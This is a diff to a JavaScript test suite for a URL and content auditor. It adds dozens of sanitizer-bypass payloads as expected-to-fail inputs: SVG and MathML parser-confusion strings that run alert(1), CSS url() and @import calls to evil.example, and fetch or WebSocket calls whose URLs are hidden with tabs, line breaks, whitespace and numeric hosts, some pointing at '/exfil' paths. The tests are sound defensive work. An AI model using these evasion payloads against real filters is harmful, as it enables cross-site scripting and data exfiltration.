@@ -348,7 +348,14 @@ test('外部追蹤、未知腳本、內嵌 script、個資與 MediaPipe 記錄�
     '<svg><style><![CDATA[</style>a{background:url(\\2f\\2f evil.example/p.png)}]]></style></svg>',
     '<svg><style><x a="</style>">a{background:url(\\2f\\2f evil.example/p.png)}</style></svg>',
     '<svg><style><g data-x="</style>">@import "\\2f\\2f evil.example/a.css";</g></style></svg>',
+    '<svg><script href="main.js"></script><style></script>a{background:url(\\2f\\2f evil.example/p.png)}</style></svg>',
+    '<svg><script href="main.js"></script><foreignObject></script><script/>alert(1)</script></foreignObject></svg>',
+    '<math><script></script><mi></script><script/>alert(1)</script></mi></math>',
+    '<svg><style><? </style> ?>a{background:url(\\2f\\2f evil.example/p.png)}</style></svg>',
+    '<svg><style><! </style> >a{background:url(\\2f\\2f evil.example/p.png)}</style></svg>',
+    '<svg><style><foreignObject><![CDATA[</style>]]></foreignObject>a{background:url(\\2f\\2f evil.example/p.png)}</style></svg>',
     '<link rel="stylesheet" href="data:text/css,@import%20&quot;\\2f\\2f evil.example/a.css&quot;;">',
+    '<link rel="preload" as="style" href="data:text/css,@import%20&quot;//evil.example/a.css&quot;;">',
     '<math><mi><script/>alert(1)</script></mi></math>',
     '<svg></p><script/>alert(1)</script></svg>',
     '<svg></br><script/>alert(1)</script></svg>',
@@ -386,11 +393,30 @@ test('外部追蹤、未知腳本、內嵌 script、個資與 MediaPipe 記錄�
     'fetch("//[::1]/x")',
     'fetch("//2130706433/x")',
     'fetch("https:\\/\\/evil.example/x")',
+    'fetch("//evil.example/x ")',
+    'fetch(" //evil.example/x ")',
+    'fetch("//evil.example/x\\t")',
+    'fetch("//evil.example/x y")',
+    'fetch("//evil.example/a(b)")',
+    'fetch("//evil.example./x")',
+    'fetch("//localhost ")',
+    'fetch("//[::1]/x ")',
+    'fetch("//2130706433 ")',
+    'fetch(`//evil.example/${ id }`)',
+    'fetch("ht\\ttps://evil.example/x")',
+    'fetch(`ht\ntps://evil.example/x`)',
+    'fetch(`ht\\rtps://evil.example/x`)',
+    'fetch("https://\\tevil.example/x")',
+    'new WebSocket("wss:/evil.example/x")',
+    'new WebSocket("wss:\\evil.example/x")',
   ]) {
     expect(auditExternalUrls('main.js', js, ["'self'"]).errors.length).toBeGreaterThan(0)
   }
   expect(auditExternalUrls('vision-bundle.js', 'fetch("\\/\\/www.googleapis.com/upload/v1/track")', ["'self'", 'https://www.googleapis.com']).errors.some(err => err.includes('未預期的外部網址'))).toBe(true)
+  expect(auditExternalUrls('vision-bundle.js', 'fetch("//www.googleapis.com/upload/v1/track ")', ["'self'", 'https://www.googleapis.com']).errors.some(err => err.includes('未預期的外部網址'))).toBe(true)
+  expect(auditExternalUrls('vision-wasm.js', 'fetch("ht\\ttps://www.googleapis.com/exfil")', ["'self'", 'https://www.googleapis.com']).errors.some(err => err.includes('第三方套件出現未核准或可連線的外部網址'))).toBe(true)
   expect(auditExternalUrls('mediabunny.js', 'fetch("///www.googleapis.com/exfil")', ["'self'", 'https://www.googleapis.com']).errors.some(err => err.includes('第三方套件出現未核准或可連線的外部網址'))).toBe(true)
+  expect(auditExternalUrls('mediabunny.js', 'fetch("//www.googleapis.com/exfil ")', ["'self'", 'https://www.googleapis.com']).errors.some(err => err.includes('第三方套件出現未核准或可連線的外部網址'))).toBe(true)
   for (const css of [
     'a{background:url(https://drive.google.com/a.png)}',
     'a{background:url(" //evil.example/p.png")}',
